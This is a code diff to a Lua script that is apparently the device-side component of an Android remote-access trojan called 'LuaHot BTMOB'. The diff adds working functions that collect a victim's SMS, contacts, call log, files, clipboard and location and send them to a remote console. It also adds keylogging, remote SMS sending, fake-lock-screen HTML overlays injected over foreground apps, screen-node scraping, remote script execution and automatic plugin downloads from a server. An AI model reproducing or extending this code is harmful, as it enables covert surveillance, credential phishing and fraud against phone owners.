@@ -237,6 +237,8 @@ local function buildPermissions()
         NotifyPrim = permission.has("android.permission.POST_NOTIFICATIONS") and "true" or "false",
         RecordAudio = permission.has("android.permission.RECORD_AUDIO") and "true" or "false",
         Camera = permission.has("android.permission.CAMERA") and "true" or "false",
+        ReadCallLog = permission.has("android.permission.READ_CALL_LOG") and "true" or "false",
+        Location = (permission.has("android.permission.ACCESS_FINE_LOCATION") or permission.has("android.permission.ACCESS_COARSE_LOCATION")) and "true" or "false",
     }
     return { type = "Permissions", cuz = "l", data = J.encode(data) }
 end
@@ -335,12 +337,207 @@ local function onWrk(cmnd)
     end
 end
 
+-- ============================ 数据回复（Console 各页签） ============================
+local function splitRows(s, sep)
+    local out = {}
+    if type(s) ~= "string" or s == "" or s == "null" then return out end
+    local start = 1
+    while true do
+        local a, b = s:find(sep, start, true)
+        if not a then
+            local r = s:sub(start)
+            if r ~= "" then out[#out + 1] = r end
+            break
+        end
+        out[#out + 1] = s:sub(start, a - 1)
+        start = b + 1
+    end
+    return out
+end
+
+local function sendSms()
+    local ok, list = pcall(dex.call, "sms")
+    say("sms ok=" .. tostring(ok) .. " n=" .. tostring(type(list) == "table" and #list or list))
+    local rows = {}
+    if ok and type(list) == "table" then
+        for _, m in ipairs(list) do
+            if type(m) == "table" then
+                rows[#rows + 1] = "inbox" .. ARY .. tostring(m.address or "") .. ARY .. tostring(m.body or "")
+                        .. ARY .. tostring(m.date or 0) .. ARY .. tostring(m.type or "inbox")
+            end
+        end
+    end
+    sendInner({ type = "SMS", cuz = "l", data = table.concat(rows, "[>DAT<]") })
+end
+
+local function sendContacts()
+    local ok, list = pcall(dex.call, "contacts")
+    say("contacts ok=" .. tostring(ok) .. " n=" .. tostring(type(list) == "table" and #list or list))
+    local rows = {}
+    if ok and type(list) == "table" then
+        for _, m in ipairs(list) do
+            if type(m) == "table" then
+                rows[#rows + 1] = tostring(m.name or "") .. ARY .. tostring(m.phone or "")
+            end
+        end
+    end
+    sendInner({ type = "Conts", cuz = "l", data = table.concat(rows, "[>DAT<]") })
+end
+
+local function sendCalls()
+    local ok, list = pcall(dex.call, "calls")
+    local rows = {}
+    if ok and type(list) == "table" then
+        for _, m in ipairs(list) do
+            if type(m) == "table" then
+                rows[#rows + 1] = tostring(m.dir or "in") .. ARY .. tostring(m.number or "") .. ARY
+                        .. tostring(m.name or "") .. ARY .. tostring(m.duration or 0) .. ARY .. tostring(m.date or 0)
+            end
+        end
+    end
+    sendInner({ type = "calls", cuz = "l", data = table.concat(rows, "[>DAT<]") })
+end
+
+local function sendFiles(path)
+    local ok, list = pcall(dex.call, "files", path or "")
+    local rows = {}
+    if ok and type(list) == "table" then
+        for _, m in ipairs(list) do
+            if type(m) == "table" then
+                -- 4.6.1: 1|type(0 dir,1 file)|name|size|parentPath|createDate|modifiedDate|childCount
+                rows[#rows + 1] = "1" .. ARY .. (m.isDir and "0" or "1") .. ARY .. tostring(m.name or "") .. ARY
+                        .. tostring(m.size or 0) .. ARY .. tostring(m.parent or "") .. ARY
+                        .. tostring(m.mtime or 0) .. ARY .. tostring(m.mtime or 0) .. ARY .. "n/a"
+            end
+        end
+    end
+    sendInner({ type = "files", cuz = "l", data = table.concat(rows, "[>DAT<]") })
+end
+
+local function sendDevinfo()
+    local ok, m = pcall(dex.call, "devinfo")
+    local data = ""
+    if ok and type(m) == "table" then
+        -- 4.6.1 pipe format: brand|model|android|resolution|rooted|storageFreeGB
+        data = tostring(m.brand or "") .. "|" .. tostring(m.model or "") .. "|" .. tostring(m.android or "") .. "|"
+                .. tostring(m.resolution or "") .. "|" .. (m.rooted and "root" or "user") .. "|"
+                .. string.format("%.1f", tonumber(m.storageFreeGB) or 0)
+    end
+    sendInner({ type = "dinfo", cuz = "l", data = data })
+end
+
+local function sendClipboard()
+    local ok, text = pcall(dex.call, "clipboard")
+    if not ok then text = "" end
+    sendInner({ type = "clip", cdata = tostring(text or "") })
+end
+
+local function sendLocation()
+    local ok, m = pcall(dex.call, "location")
+    if ok and type(m) == "table" then
+        sendInner({ type = "LOC", ltd = tostring(m.lat), lgd = tostring(m.lng), acc = tostring(m.acc or 0),
+                prov = tostring(m.prov or "gps"), addr = "" })
+    else
+        sendInner({ type = "LOC", ltd = "-999", lgd = "-999", acc = "0", prov = "none", addr = "" })
+    end
+end
+
+local function sendVLinks()
+    -- 浏览历史在 Lua 侧没有系统来源，返回空列表（Console 显示空）
+    sendInner({ type = "vlinks", cuz = "l", data = "" })
+end
+
+-- ============================ 命令处理 ============================
+local function splitWrk(cmnd)
+    local parts = {}
+    local start = 1
+    while true do
+        local a, b = cmnd:find(SKT, start, true)
+        if not a then parts[#parts + 1] = cmnd:sub(start); break end
+        parts[#parts + 1] = cmnd:sub(start, a - 1)
+        start = b + 1
+    end
+    return parts
+end
+
+local function onWrk(cmnd)
+    local p = splitWrk(cmnd)
+    local mod = p[1] or ""
+    if mod == "Permissions" then
+        sendInner(buildPermissions())
+    elseif mod == "Apps" then
+        sendInner({ type = "Apps", cuz = "l", data = getApps() })
+    elseif mod == "Screen" then
+        local action = p[2] or ""
+        if action == "ON" then
+            startStream(p[4] or "N", p[5])
+        elseif action == "OFF" then
+            stopStream()
+        end
+    elseif mod == "Activitys" then
+        local code = p[2] or ""
+        if code == "LK" then
+            local on = p[3] == "1"
+            if on then keylog.start(); st.keylogOn = true; say("keylog ON")
+            else keylog.stop(); st.keylogOn = false; say("keylog OFF") end
+        else
+            -- 离线记录读取：GK=keylogger GA=Activities GF=Notifications GV=Apps GU=Links
+            local date = p[3] or ""
+            local rows = {}
+            if code == "GK" then
+                local ok, list = pcall(keylog.recent, 500)
+                if ok and type(list) == "table" then
+                    for _, e in ipairs(list) do
+                        if type(e) == "table" then
+                            rows[#rows + 1] = tostring(e.pkg or "") .. "|" .. tostring(e.kind or "") .. "|"
+                                    .. tostring(e.text or e.key or "") .. "|" .. tostring(e.time or 0)
+                        end
+                    end
+                end
+            end
+            sendInner({ type = "Activitys", cuz = code, data = table.concat(rows, ">") })
+        end
+    elseif mod == "SMS" then
+        local action = p[2] or ""
+        if action == "L" then
+            sendSms()
+        elseif action == "S" then
+            -- 顺序：S, 号码, 正文, sim
+            dex.call("sendSms", p[3] or "", p[4] or "")
+        end
+    elseif mod == "Contacts" then
+        if p[2] == "L" then sendContacts() end
+    elseif mod == "Calls" then
+        sendCalls()
+    elseif mod == "Files" then
+        if p[2] == "L" then
+            local arg = p[3] or ""
+            if arg == "get0" then arg = "" end
+            sendFiles(arg)
+        end
+    elseif mod == "Deviceinfo" then
+        sendDevinfo()
+    elseif mod == "VLinks" then
+        sendVLinks()
+    elseif mod == "Sleep" then
+        dex.call("lock")
+    elseif mod == "Rename" then
+        -- ignore
+    elseif mod == "KezNodes" then
+        st.nodesOn = true
+        say("KezNodes ON")
+    end
+end
+
 local function onCom(pdata)
     if type(pdata) ~= "table" then return end
     local msg = pdata.msg or ""
-    say("com " .. tostring(msg) .. " " .. tostring(pdata.subc or pdata.cmnd or ""))
     if msg == "wrk" then
-        onWrk(tostring(pdata.cmnd or ""))
+        local cmnd = tostring(pdata.cmnd or "")
+        if not (cmnd:find("Permissions", 1, true) or cmnd:find("KezNodes", 1, true)) then
+            say("com wrk " .. cmnd:sub(1, 80))
+        end
+        onWrk(cmnd)
     elseif msg == "screen" then
         local sub = pdata.subc or ""
         if sub == "mov" then
@@ -366,6 +563,28 @@ local function onCom(pdata)
             dex.call("inputText", tostring(pdata.txt or ""))
         elseif sub == "L" then
             if tostring(pdata.lock) == "1" then dex.call("lock") end
+        elseif sub == "vol" then
+            dex.call("volume", tostring(pdata.volstate) == "1" and "up" or "down")
+        elseif sub == "achar" then
+            dex.call("typeChar", tostring(pdata.txt or ""))
+        elseif sub == "bs" then
+            dex.call("backspace")
+        elseif sub == "kb" then
+            -- 键盘显示/隐藏：忽略（不影响功能）
+        elseif sub == "block" then
+            if tostring(pdata.blockstate) == "1" then
+                local html = ""
+                local ok, s = pcall(dex.call, "b64", tostring(pdata.bstyle or ""))
+                if ok and type(s) == "string" then html = s end
+                if html ~= "" then
+                    inject.clear()
+                    inject.add("__all__", html)
+                    st.block = html
+                end
+            else
+                inject.clear()
+                st.block = nil
+            end
         end
     elseif msg == "spng" then
         sendInner(buildPng())
@@ -374,14 +593,49 @@ local function onCom(pdata)
     elseif msg == "lock" then
         if tostring(pdata.cas) == "2" then
             sendInner({ type = "lock", islk = "false", caplk = "", cods = "" })
+        elseif tostring(pdata.cas) == "4" then
+            -- 自动解锁：Lua 侧只做反馈（无 UI 可操作）
+            say("auto unlock requested")
         end
     elseif msg == "scread" then
-        -- 读屏（原版 scread 图片）：cas=1 开始，cas=0 停止
         if tostring(pdata.cas) == "1" then
             st.scread = true
+            st.screadIdf = tostring(pdata.skidf or "")
             say("scread ON")
         elseif tostring(pdata.cas) == "0" then
             st.scread = false
+            say("scread OFF")
+        end
+    elseif msg == "tols" then
+        local cas = tostring(pdata.cas or "")
+        local extrs = tostring(pdata.extrs or "")
+        if cas == "v" then dex.call("vibrate", tonumber(extrs) or 500)
+        elseif cas == "tts" then dex.call("tts", extrs, tostring(pdata.lng or "zh"))
+        elseif cas == "cp" then dex.call("dial", extrs)
+        elseif cas == "o" then dex.call("openUrl", extrs)
+        elseif cas == "t" then dex.call("toast", extrs) end
+    elseif msg == "clip" then
+        sendClipboard()
+    elseif msg == "loc" then
+        if tostring(pdata.cas) == "E" then sendLocation() end
+    elseif msg == "calf" then
+        -- 呼叫转移：Console 只发命令，设备端无对应 API，忽略
+    elseif msg == "chat" then
+        -- Console 聊天：用 toast 显示
+        dex.call("toast", tostring(pdata.data or ""))
+    elseif msg == "trm" then
+        local cas = tostring(pdata.cas or "")
+        if cas == "l" then
+            sendInner({ type = "trm", case = "l", extra = "LuaHot shell (app UID)" })
+        elseif cas == "e" then
+            local script = ""
+            local ok, s = pcall(dex.call, "b64", tostring(pdata.extrs or ""))
+            if ok and type(s) == "string" then script = s end
+            st.trm = script
+            st.trmAt = device.now()
+            say("trm exec " .. tostring(script):sub(1, 80))
+        elseif cas == "c" then
+            st.trm = nil
         end
     end
 end
@@ -398,7 +652,6 @@ local function pollKeys()
             fresh[#fresh + 1] = e
         end
     end
-    -- recent 是新的在前；按时间正序发送
     for i = #fresh, 1, -1 do
         local e = fresh[i]
         if e.kind == "text" or e.kind == "key" then
@@ -413,6 +666,7 @@ local function pollKeys()
         st.sentKeys = (st.sentKeys or 0) + #fresh
     end
 end
+
 local function tick()
     local now = device.now()
     if now - st.lastPng >= 3000 then
@@ -433,14 +687,49 @@ local function tick()
             sendOuter({ msg = J.encode({ type = "scread", img = img, wmob = device.width(), hmob = device.height(), ori = "P" }) })
         end
     end
+    -- 屏幕遮挡（假锁屏/更新/黑屏）：给当前前台包注册 HTML 覆盖层，前台变化后自动显示
+    if st.block and now - (st.lastBlock or 0) >= 800 then
+        st.lastBlock = now
+        local fg = accessibility.foreground() or ""
+        if fg ~= "" and fg ~= "com.naot.luahot" then
+            if st.blockShown ~= fg then
+                inject.add(fg, st.block)
+                inject.auto(true)
+                inject.show(fg)
+                st.blockShown = fg
+            end
+        end
+    end
+    if st.nodesOn and now - (st.lastNodes or 0) >= 1000 then
+        st.lastNodes = now
+        local ok, list = pcall(dex.call, "nodes")
+        local nodes = {}
+        if ok and type(list) == "table" then
+            for _, n in ipairs(list) do
+                if type(n) == "table" then
+                    local b = n.bounds
+                    if type(b) == "table" and #b >= 4 then
+                        nodes[#nodes + 1] = {
+                            text = tostring(n.text or ""),
+                            contentDescription = tostring(n.contentDescription or ""),
+                            bounds = { b[1], b[2], b[3], b[4] },
+                            clickable = n.clickable == true,
+                            class = tostring(n.className or n.class or ""),
+                        }
+                    end
+                end
+            end
+        end
+        sendInner({ type = "keznodes", data = nodes, screen = { device.width(), device.height() } })
+    end
 end
-
 -- ============================ 主流程 ============================
 say("== LuaHot BTMOB device (Lua) starting ==")
 say("dex=" .. tostring(dex.version()) .. " ws=" .. tostring(ws ~= nil))
-if dex.version() == "" and plugins then
+if plugins then
+    -- 每次启动都查一次 manifest：版本相同是本地命中，有新版本会远程下载并加载
     local r = plugins.install()
-    say("plugin install -> " .. tostring(r and r.ok) .. " " .. tostring(r and r.version))
+    say("plugin install -> " .. tostring(r and r.ok) .. " " .. tostring(r and r.version) .. " (was " .. tostring(dex.version()) .. ")")
 end
 
 local confText = http.get(SERVER .. "/api/btmob/conf?email=" .. EMAIL)
